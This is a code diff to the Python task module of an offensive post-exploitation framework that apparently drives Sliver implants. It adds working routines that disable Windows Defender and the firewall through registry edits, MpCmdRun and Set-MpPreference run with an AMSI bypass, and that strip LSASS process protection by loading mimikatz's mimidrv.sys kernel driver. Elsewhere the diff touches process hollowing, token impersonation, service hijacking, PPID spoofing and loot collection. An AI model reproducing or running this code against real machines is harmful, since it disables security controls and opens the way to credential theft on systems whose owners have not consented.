@@ -11,9 +11,10 @@ from pathlib import Path
 from .base import (
     BaseOperation, save_loot_file, extract_download_data,
     execute_assembly_sacrificial, execute_assembly_inprocess,
-    execute_long, sideload_with_params,
+    execute_long, sideload_with_params, upload_overwrite, get_target_obj,
     parse_process_params, parse_execute_params,
     parse_shellcode_params, resolve_shellcode_pid, resolve_ppid,
+    _await_beacon_result,
 )
 
 
@@ -24,7 +25,7 @@ async def run_hollow(op_id: str, session_id: str, params: dict):
         process: Target process to hollow (e.g. WerFault.exe)
         shellcode_path: Local path to shellcode binary on operator machine
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     process = params.get("process", "WerFault.exe").strip()
@@ -92,7 +93,7 @@ async def run_seatbelt(op_id: str, session_id: str, params: dict):
         interesting: Run ScheduledTasks PowerShellEvents LogonEvents ExplicitLogonEvents -q
         all_checks: Run -group=all
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     # Parse checkbox selections into Seatbelt argument strings
@@ -183,7 +184,7 @@ async def run_privesccheck(op_id: str, session_id: str, params: dict):
         standard: Run Invoke-PrivescCheck -Extended (HTML report)
         heavy: Run Invoke-PrivescCheck -Extended -Risky -Audit -Experimental (HTML report)
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     def _is_checked(val):
@@ -294,7 +295,7 @@ async def run_privesccheck_sharpsh(op_id: str, session_id: str, params: dict):
         standard: Run Invoke-PrivescCheck -Extended
         heavy: Run Invoke-PrivescCheck -Extended -Risky -Audit -Experimental
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     script_url = params.get("script_url", "").strip()
@@ -386,7 +387,7 @@ async def run_adpeas_cradle(op_id: str, session_id: str, params: dict):
     Parameters (from action template):
         cradle: PowerShell cradle command to load adPEAS.ps1
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     cradle = params.get("cradle", "").strip()
@@ -447,7 +448,7 @@ async def run_enable_rdp(op_id: str, session_id: str, params: dict):
     Parameters (from action template):
         restricted_admin: Enable Restricted Admin mode (checkbox)
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     def _is_checked(val):
@@ -557,7 +558,7 @@ async def run_enable_winrm(op_id: str, session_id: str, params: dict):
 
     Uses sharpsh to bypass AMSI/CLM and execute Enable-PSRemoting in-memory.
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     # Locate the sharpsh alias assembly
@@ -608,64 +609,127 @@ async def run_enable_winrm(op_id: str, session_id: str, params: dict):
 
 
 async def run_disable_defender(op_id: str, session_id: str, params: dict):
-    """Disable Windows Defender protections via sharpsh Set-MpPreference.
+    """Disable Windows Defender and firewall via multiple techniques.
 
-    Uses sharpsh to bypass AMSI/CLM and execute Set-MpPreference to disable
-    real-time monitoring, IOAV protection, and intrusion prevention.
+    Runs five steps sequentially:
+      1. Remove Defender definitions via MpCmdRun.exe
+      2. Registry: DisableRealtimeMonitoring
+      3. Registry: DisableBehaviorMonitoring
+      4. PowerShell Set-MpPreference via sharpsh (IPS, IOAV, real-time)
+      5. Disable Windows Firewall via netsh
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
-    # Locate the sharpsh alias assembly
-    from .bof import get_alias_path
-
-    alias_path = get_alias_path("sharpsh")
-    if alias_path is None:
-        op.log(
-            "sharpsh not found -- install via: armory install sharpsh",
-            level="error",
-        )
-        return
-
-    assembly_data = alias_path.read_bytes()
-    op.log(f"Loaded sharpsh: {alias_path.name} ({len(assembly_data)} bytes)")
-
-    # Resolve process spoofing config
     proc_cfg = parse_process_params(params)
     ppid = await resolve_ppid(session, proc_cfg["ppid"])
     proc_args_str = " ".join(proc_cfg["process_args"])
     op.log(f"Process config: {proc_cfg['process']} {proc_args_str} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
 
-    invoke_cmd = (
-        "Set-MpPreference "
-        "-DisableIntrusionPreventionSystem $true "
-        "-DisableIOAVProtection $true "
-        "-DisableRealtimeMonitoring $true"
-    )
-    arg_list = ["-t", "20", "-c", invoke_cmd]
-    op.log(f"[*] execute-assembly --in-process -- sharpsh -t 20 -c \"{invoke_cmd}\"")
-
+    # ── Step 1: Remove Defender definitions ──
+    mpcmd = r"C:\Program Files\Windows Defender\MpCmdRun.exe"
+    step1_args = ["-removedefinitions", "-all"]
+    op.log_cmd("execute", mpcmd, step1_args)
     try:
-        result = await execute_assembly_inprocess(
-            session,
-            assembly=assembly_data,
-            arguments=arg_list,
-            timeout=120,
-            process=proc_cfg["process"],
-            ppid=ppid,
-            process_args=proc_cfg["process_args"],
-        )
-
-        if result.Response and result.Response.Err:
-            op.log(f"Disable Defender error: {result.Response.Err}", level="error")
-            return
-
-        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
-        if output.strip():
-            op.log(f"Output:\n{output.strip()}")
-        op.log("Defender disabled: real-time monitoring, IOAV, IPS all set to $true")
+        result = await execute_long(session, mpcmd, step1_args, output=True, timeout=60, ppid=ppid)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        if stdout.strip():
+            op.log(f"MpCmdRun: {stdout.strip()}")
+        if stderr.strip():
+            op.log(f"MpCmdRun stderr: {stderr.strip()}", level="warn")
     except Exception as e:
-        op.log(f"Disable Defender failed: {e}", level="error")
+        op.log(f"Remove definitions failed: {e}", level="error")
+
+    # ── Step 2: Registry — DisableRealtimeMonitoring ──
+    reg_exe = r"C:\Windows\System32\reg.exe"
+    step2_args = [
+        "ADD", r"HKLM\SOFTWARE\Policies\Microsoft\Windows Defender",
+        "/v", "DisableRealtimeMonitoring", "/t", "REG_DWORD", "/d", "1", "/f",
+    ]
+    op.log_cmd("execute", reg_exe, step2_args)
+    try:
+        result = await execute_long(session, reg_exe, step2_args, output=True, timeout=30, ppid=ppid)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        if stdout.strip():
+            op.log(f"REG DisableRealtimeMonitoring: {stdout.strip()}")
+        if stderr.strip():
+            op.log(f"REG stderr: {stderr.strip()}", level="warn")
+    except Exception as e:
+        op.log(f"REG DisableRealtimeMonitoring failed: {e}", level="error")
+
+    # ── Step 3: Registry — DisableBehaviorMonitoring ──
+    step3_args = [
+        "ADD", r"HKLM\SOFTWARE\Policies\Microsoft\Windows Defender",
+        "/v", "DisableBehaviorMonitoring", "/t", "REG_DWORD", "/d", "1", "/f",
+    ]
+    op.log_cmd("execute", reg_exe, step3_args)
+    try:
+        result = await execute_long(session, reg_exe, step3_args, output=True, timeout=30, ppid=ppid)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        if stdout.strip():
+            op.log(f"REG DisableBehaviorMonitoring: {stdout.strip()}")
+        if stderr.strip():
+            op.log(f"REG stderr: {stderr.strip()}", level="warn")
+    except Exception as e:
+        op.log(f"REG DisableBehaviorMonitoring failed: {e}", level="error")
+
+    # ── Step 4: Set-MpPreference via sharpsh ──
+    from .bof import get_alias_path
+
+    alias_path = get_alias_path("sharpsh")
+    if alias_path is None:
+        op.log("sharpsh not found -- install via: armory install sharpsh (skipping Set-MpPreference)", level="warn")
+    else:
+        assembly_data = alias_path.read_bytes()
+        op.log(f"Loaded sharpsh: {alias_path.name} ({len(assembly_data)} bytes)")
+
+        invoke_cmd = (
+            "Set-MpPreference "
+            "-DisableIntrusionPreventionSystem $true "
+            "-DisableIOAVProtection $true "
+            "-DisableRealtimeMonitoring $true"
+        )
+        arg_list = ["-t", "20", "-c", invoke_cmd]
+        op.log(f'[*] execute-assembly --in-process -- sharpsh -t 20 -c "{invoke_cmd}"')
+
+        try:
+            result = await execute_assembly_inprocess(
+                session,
+                assembly=assembly_data,
+                arguments=arg_list,
+                timeout=120,
+                process=proc_cfg["process"],
+                ppid=ppid,
+                process_args=proc_cfg["process_args"],
+            )
+
+            if result.Response and result.Response.Err:
+                op.log(f"Set-MpPreference error: {result.Response.Err}", level="error")
+            else:
+                output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+                if output.strip():
+                    op.log(f"Set-MpPreference output:\n{output.strip()}")
+        except Exception as e:
+            op.log(f"Set-MpPreference failed: {e}", level="error")
+
+    # ── Step 5: Disable Windows Firewall ──
+    step5_args = ["/c", "NetSh Advfirewall set allprofiles state off"]
+    op.log_cmd("execute", "cmd.exe", step5_args)
+    try:
+        result = await execute_long(session, "cmd.exe", step5_args, output=True, timeout=30, ppid=ppid)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        if stdout.strip():
+            op.log(f"NetSh: {stdout.strip()}")
+        if stderr.strip():
+            op.log(f"NetSh stderr: {stderr.strip()}", level="warn")
+    except Exception as e:
+        op.log(f"Disable firewall failed: {e}", level="error")
+
+    op.log("Defender/firewall disable sequence complete")
 
 
 async def run_service_privesc(op_id: str, session_id: str, params: dict):
@@ -678,7 +742,7 @@ async def run_service_privesc(op_id: str, session_id: str, params: dict):
     Parameters (from action template):
         service_name: Name of the Windows service to hijack (e.g. SNMPTRAP)
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     service_name = params.get("service_name", "").strip()
@@ -692,7 +756,7 @@ async def run_service_privesc(op_id: str, session_id: str, params: dict):
     op.log(f"Execute config: PPID {exec_cfg['ppid']} -> {ppid or 'none'}")
 
     # Get the current session username for the net localgroup command
-    username = getattr(session._session, "Username", "")
+    username = getattr(get_target_obj(session), "Username", "")
     if not username:
         op.log("Could not determine session username", level="error")
         return
@@ -763,7 +827,7 @@ async def run_sharpup(op_id: str, session_id: str, params: dict):
     Parameters (from action template):
         arguments: Arguments to pass to SharpUp (default: "audit")
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     arguments = params.get("arguments", "audit").strip()
@@ -788,15 +852,19 @@ async def run_sharpup(op_id: str, session_id: str, params: dict):
     proc_args_str = " ".join(proc_cfg["process_args"])
     op.log(f"Process config: {proc_cfg['process']} {proc_args_str} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
 
-    result = await execute_assembly_sacrificial(
-        session,
-        assembly_data,
-        arguments=arguments,
-        timeout=300,
-        process=proc_cfg["process"],
-        ppid=ppid,
-        process_args=proc_cfg["process_args"],
-    )
+    try:
+        result = await execute_assembly_sacrificial(
+            session,
+            assembly_data,
+            arguments=arguments,
+            timeout=600,
+            process=proc_cfg["process"],
+            ppid=ppid,
+            process_args=proc_cfg["process_args"],
+        )
+    except Exception as e:
+        op.log(f"SharpUp failed: {e}", level="error")
+        return
 
     if result.Response and result.Response.Err:
         op.log(f"SharpUp error: {result.Response.Err}", level="error")
@@ -819,7 +887,7 @@ async def run_sharpup(op_id: str, session_id: str, params: dict):
 
 async def run_sa_whoami(op_id: str, session_id: str, params: dict):
     """Execute sa-whoami BOF to enumerate current user, groups, and privileges."""
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     from .bof import call_bof, get_bof_path
@@ -863,7 +931,7 @@ async def run_snaffler(op_id: str, session_id: str, params: dict):
         filepath: Path to Snaffler.exe assembly
         arguments: Arguments to pass to Snaffler (default: "-s")
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     arguments = params.get("arguments", "-s").strip()
@@ -927,7 +995,7 @@ async def run_group3r(op_id: str, session_id: str, params: dict):
         filepath: Path to Group3r.exe assembly
         arguments: Arguments to pass to Group3r (default: "-s -w -a 3")
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     arguments = params.get("arguments", "-s -w -a 3").strip()
@@ -990,7 +1058,7 @@ async def run_impersonate(op_id: str, session_id: str, params: dict):
     Uses Sliver's impersonate RPC to steal and apply a user's token
     to the current session. Subsequent commands run as the impersonated user.
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     username = params.get("username", "").strip()
@@ -1002,6 +1070,7 @@ async def run_impersonate(op_id: str, session_id: str, params: dict):
 
     try:
         result = await session.impersonate(username)
+        result = await _await_beacon_result(result)
 
         if result.Response and result.Response.Err:
             op.log(f"Impersonate failed: {result.Response.Err}", level="error")
@@ -1018,7 +1087,7 @@ async def run_mssqland(op_id: str, session_id: str, params: dict):
     Builds the MSSQLand CLI:
         /h:<target> /c:<auth> [/u:<user> /p:<pass> /d:<domain>] [/l:"<links>"] /a:<action> ["<action_args>"]
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     filepath = params.get("filepath", "").strip()
@@ -1136,7 +1205,7 @@ async def run_generic_assembly(op_id: str, session_id: str, params: dict):
         filepath: Local path to the .NET assembly
         arguments: Arguments to pass to the assembly
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     filepath = params.get("filepath", "").strip()
@@ -1187,6 +1256,10 @@ async def run_generic_assembly(op_id: str, session_id: str, params: dict):
                 size_bytes=len(output),
             )
             op.log(f"Output collected ({len(output)} bytes)")
+            display = output[:102400]
+            if len(output) > 102400:
+                display += f"\n\n[... truncated, {len(output):,} bytes total — see Results for full output]"
+            op.log(display, level="output")
         else:
             op.log("Assembly executed (no output)")
     except Exception as e:
@@ -1199,7 +1272,7 @@ async def run_generic_shellcode(op_id: str, session_id: str, params: dict):
     Parameters (from action template):
         filepath: Local path to the shellcode binary
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     filepath = params.get("filepath", "").strip()
@@ -1236,7 +1309,7 @@ async def run_generic_execute(op_id: str, session_id: str, params: dict):
         process: Process to execute (default: powershell.exe)
         arguments: Arguments string
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     process = params.get("process", "powershell.exe").strip()
@@ -1280,6 +1353,10 @@ async def run_generic_execute(op_id: str, session_id: str, params: dict):
                 size_bytes=len(stdout),
             )
             op.log(f"Output collected ({len(stdout)} bytes)")
+            display = stdout[:102400]
+            if len(stdout) > 102400:
+                display += f"\n\n[... truncated, {len(stdout):,} bytes total — see Results for full output]"
+            op.log(display, level="output")
         else:
             op.log("Executed (no stdout)")
     except Exception as e:
@@ -1294,7 +1371,7 @@ async def run_generic_sideload(op_id: str, session_id: str, params: dict):
         arguments: Arguments to pass
         entry_point: DLL entry point function name
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     filepath = params.get("filepath", "").strip()
@@ -1337,9 +1414,9 @@ async def run_generic_sideload(op_id: str, session_id: str, params: dict):
             op.log(f"sideload error: {result.Response.Err}", level="error")
             return
 
-        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+        output = result.Result if result.Result else ""
         if output.strip():
-            local = save_loot_file(op.op_id, op.session_id, "sideload_output.txt", output.encode())
+            local = save_loot_file(op.op_id, op.session_id, "sideload_output.txt", output.encode("utf-8"))
             op.store_loot(
                 "execution",
                 f"{dll_path.name} Output",
@@ -1348,7 +1425,247 @@ async def run_generic_sideload(op_id: str, session_id: str, params: dict):
                 size_bytes=len(output),
             )
             op.log(f"Output collected ({len(output)} bytes)")
+            display = output[:102400]
+            if len(output) > 102400:
+                display += f"\n\n[... truncated, {len(output):,} bytes total — see Results for full output]"
+            op.log(display, level="output")
         else:
             op.log("Sideload executed (no output)")
     except Exception as e:
         op.log(f"sideload failed: {e}", level="error")
+
+
+async def run_disable_ppl(op_id: str, session_id: str, params: dict):
+    """Disable LSA Protection (PPL) via mimidrv.sys + mimikatz.
+
+    Two modes:
+        extension — Upload mimidrv.sys, locate the mimikatz armory extension,
+                    register + call it with driver load + PPL removal commands.
+        manual   — Upload mimidrv.sys, create/start a kernel service via
+                    sc.exe, then sideload mimikatz.exe to remove protection.
+
+    Parameters (from action template):
+        mode: "extension" or "manual"
+        mimidrv_path: Local path to mimidrv.sys
+        mimikatz_path: Local path to mimikatz.exe (manual mode only)
+    """
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    mode = params.get("mode", "extension").strip()
+    mimidrv_path = Path(params.get("mimidrv_path", "").strip())
+
+    if not mimidrv_path or not mimidrv_path.exists():
+        op.log(f"mimidrv.sys not found: {mimidrv_path}", level="error")
+        return
+
+    exec_cfg = parse_execute_params(params)
+    ppid = await resolve_ppid(session, exec_cfg["ppid"])
+
+    # Upload mimidrv.sys
+    driver_data = mimidrv_path.read_bytes()
+    remote_driver = r"C:\Windows\Tasks\mimidrv.sys"
+    op.log(f"[*] upload -- {mimidrv_path.name} -> {remote_driver} ({len(driver_data)} bytes)")
+    try:
+        await upload_overwrite(session, remote_driver, driver_data)
+    except Exception as e:
+        op.log(f"Upload mimidrv.sys failed: {e}", level="error")
+        return
+
+    if mode == "manual":
+        mimikatz_path = Path(params.get("mimikatz_path", "").strip())
+        if not mimikatz_path or not mimikatz_path.exists():
+            op.log(f"mimikatz.exe not found: {mimikatz_path}", level="error")
+            return
+        await _disable_ppl_manual(op, session, mimikatz_path, remote_driver, ppid, params)
+    else:
+        await _disable_ppl_extension(op, session, remote_driver, ppid, params)
+
+
+async def _disable_ppl_extension(op, session, remote_driver, ppid, params):
+    """Extension mode: locate mimikatz armory extension, register + call it."""
+    import hashlib
+    import json as _json
+    from .bof import _find_extension_dir
+
+    ext_dir = _find_extension_dir("mimikatz")
+    if ext_dir is None:
+        op.log(
+            "mimikatz extension not found -- install via: armory install mimikatz",
+            level="error",
+        )
+        return
+
+    # Read extension.json to find the binary and entrypoint
+    manifest = ext_dir / "extension.json"
+    if not manifest.exists():
+        op.log(f"extension.json not found in {ext_dir}", level="error")
+        return
+
+    meta = _json.loads(manifest.read_text())
+    ext_files = meta.get("files", [])
+    ext_bin = None
+    for entry in ext_files:
+        candidate = ext_dir / entry["path"]
+        if candidate.exists():
+            ext_bin = candidate
+            break
+    if ext_bin is None:
+        op.log(f"mimikatz binary not found in {ext_dir}", level="error")
+        return
+
+    ext_data = ext_bin.read_bytes()
+    ext_name = hashlib.sha256(ext_data).hexdigest()
+    entrypoint = meta.get("entrypoint", "mimikatz")
+    init = meta.get("init", "")
+    op.log(f"Loaded mimikatz extension: {ext_bin.name} ({len(ext_data)} bytes)")
+
+    # Register the extension on the implant
+    try:
+        extensions = await session.list_extensions()
+        already = ext_name in list(extensions.Names)
+    except Exception:
+        already = False
+
+    if not already:
+        op.log("[*] Registering mimikatz extension on implant")
+        await session.register_extension(name=ext_name, data=ext_data, goos="windows", init=init)
+
+    mimi_args = (
+        'privilege::debug '
+        'token::elevate '
+        '!+ '
+        '!processprotect /process:lsass.exe /remove '
+        'exit'
+    )
+    op.log(f'[*] call_extension -- mimikatz {mimi_args}')
+
+    try:
+        result = await session.call_extension(ext_name, entrypoint, mimi_args.encode("utf-8"))
+
+        if result.Response and result.Response.Err:
+            op.log(f"mimikatz error: {result.Response.Err}", level="error")
+            return
+
+        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+        if output.strip():
+            local = save_loot_file(op.op_id, op.session_id, "disable_ppl_output.txt", output.encode())
+            op.store_loot(
+                "execution",
+                "Disable PPL (extension)",
+                file_path=local,
+                description="mimikatz PPL removal via driver extension",
+                size_bytes=len(output),
+            )
+            op.log(f"Output collected ({len(output)} bytes)")
+            display = output[:102400]
+            if len(output) > 102400:
+                display += f"\n\n[... truncated, {len(output):,} bytes total — see Results for full output]"
+            op.log(display, level="output")
+        else:
+            op.log("mimikatz executed (no output)")
+
+        op.log("PPL removal complete — LSASS should no longer be protected")
+    except Exception as e:
+        op.log(f"mimikatz extension call failed: {e}", level="error")
+
+
+async def _disable_ppl_manual(op, session, mimikatz_path, remote_driver, ppid, params):
+    """Manual mode: create kernel service via sc.exe, then sideload mimikatz."""
+    # Step 1: clean up any existing mimidrv service, then create
+    try:
+        await execute_long(session, "cmd.exe", ["/c", "sc stop mimidrv"], output=True, timeout=15, ppid=ppid)
+    except Exception:
+        pass
+    try:
+        await execute_long(session, "cmd.exe", ["/c", "sc delete mimidrv"], output=True, timeout=15, ppid=ppid)
+    except Exception:
+        pass
+
+    sc_create_cmd = f"sc create mimidrv binPath= {remote_driver} type= kernel start= demand"
+    sc_create_args = ["/c", sc_create_cmd]
+    op.log_cmd("execute", "cmd.exe", sc_create_args)
+    try:
+        result = await execute_long(session, "cmd.exe", sc_create_args, output=True, timeout=30, ppid=ppid)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        if stdout.strip():
+            op.log(f"sc create: {stdout.strip()}")
+        if stderr.strip():
+            op.log(f"sc create stderr: {stderr.strip()}", level="warn")
+    except Exception as e:
+        op.log(f"sc create failed: {e}", level="error")
+        return
+
+    # Step 2: sc start mimidrv
+    sc_start_args = ["/c", "sc start mimidrv"]
+    op.log_cmd("execute", "cmd.exe", sc_start_args)
+    try:
+        result = await execute_long(session, "cmd.exe", sc_start_args, output=True, timeout=30, ppid=ppid)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        if stdout.strip():
+            op.log(f"sc start: {stdout.strip()}")
+        if stderr.strip():
+            op.log(f"sc start stderr: {stderr.strip()}", level="warn")
+    except Exception as e:
+        op.log(f"sc start failed: {e}", level="error")
+        return
+
+    # Step 3: sideload mimikatz.exe with PPL removal commands
+    mimikatz_data = mimikatz_path.read_bytes()
+    op.log(f"Loaded mimikatz: {mimikatz_path.name} ({len(mimikatz_data)} bytes)")
+
+    proc_cfg = parse_process_params(params)
+    mimi_args = (
+        '"privilege::debug" '
+        '"token::elevate" '
+        '"!processprotect /process:lsass.exe /remove" '
+        '"exit"'
+    )
+    op.log(f'[*] sideload -- mimikatz {mimi_args}')
+
+    try:
+        result = await sideload_with_params(
+            session,
+            data=mimikatz_data,
+            process_name=proc_cfg["process"],
+            arguments=mimi_args,
+            ppid=ppid,
+            process_args=proc_cfg["process_args"],
+            timeout=120,
+        )
+
+        if result.Response and result.Response.Err:
+            op.log(f"mimikatz sideload error: {result.Response.Err}", level="error")
+            return
+
+        output = result.Result if result.Result else ""
+        if output.strip():
+            local = save_loot_file(op.op_id, op.session_id, "disable_ppl_output.txt", output.encode("utf-8"))
+            op.store_loot(
+                "execution",
+                "Disable PPL (manual)",
+                file_path=local,
+                description="mimikatz PPL removal via manual sc driver + sideload",
+                size_bytes=len(output),
+            )
+            op.log(f"Output collected ({len(output)} bytes)")
+            display = output[:102400]
+            if len(output) > 102400:
+                display += f"\n\n[... truncated, {len(output):,} bytes total — see Results for full output]"
+            op.log(display, level="output")
+        else:
+            op.log("mimikatz sideload executed (no output)")
+
+        op.log("PPL removal complete — LSASS should no longer be protected")
+    except Exception as e:
+        op.log(f"mimikatz sideload failed: {e}", level="error")
+    finally:
+        # Clean up: stop and delete the driver service
+        try:
+            op.log("[*] Cleaning up mimidrv service")
+            await execute_long(session, "cmd.exe", ["/c", "sc stop mimidrv"], output=True, timeout=15, ppid=ppid)
+            await execute_long(session, "cmd.exe", ["/c", "sc delete mimidrv"], output=True, timeout=15, ppid=ppid)
+        except Exception:
+            op.log("Could not clean up mimidrv service", level="debug")
